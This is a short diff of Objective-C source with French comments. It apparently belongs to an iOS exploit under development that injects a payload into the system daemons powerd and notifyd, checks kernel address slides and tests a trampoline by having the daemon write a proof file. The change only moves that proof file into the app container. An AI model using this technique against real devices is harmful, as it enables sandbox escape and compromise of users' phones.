@@ -2015,7 +2015,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S39 (v218): lectures de slide reactives, verification de l'adresse =====
+        // ===== S39 (v219): temoin dans le conteneur de l'app (10 qwords) =====
         //
         // v200 a mesure l'appel systeme du fil de powerd :
         //   S37_SYSCALL pc=0x245f091e4 m24=d2803350 m28=d4001001
@@ -2105,6 +2105,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         // alors que 12 qwords epuise l'ANE.
         //
         // v210 : test discriminant.  v208b et la tentative 2 de la serie ont
+        //
+        // v219 : v218 a mesure que les deux slides sont egaux
+        // (0x800000000fb30000 des deux cotes) : l'adresse du trampoline est
+        // donc correcte, et l'hypothese restante est que notifyd refuse
+        // l'ecriture dans /private/var/tmp.  Le temoin passe dans le conteneur
+        // de l'app (`<conteneur>/D`, 10 qwords) : c'est le chemin que powerd
+        // avait su ecrire en v205.
         // livre (livre=1) sans produire de preuve, alors qu'en v205 le
         // trampoline creat avait bien cree son fichier.  x0 et la charge utile
         // sont donc corrects, et c'est system() — donc posix_spawn — qui
@@ -2173,7 +2180,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             NSString *proofPath =
                 [NSTemporaryDirectory() stringByAppendingPathComponent:@"r"];
             NSString *deliveredPath =
-                @"/private/var/tmp/T";
+                [NSHomeDirectory() stringByAppendingPathComponent:@"D"];
             if (inject) {
                 [[NSFileManager defaultManager] removeItemAtPath:proofPath
                                                           error:nil];
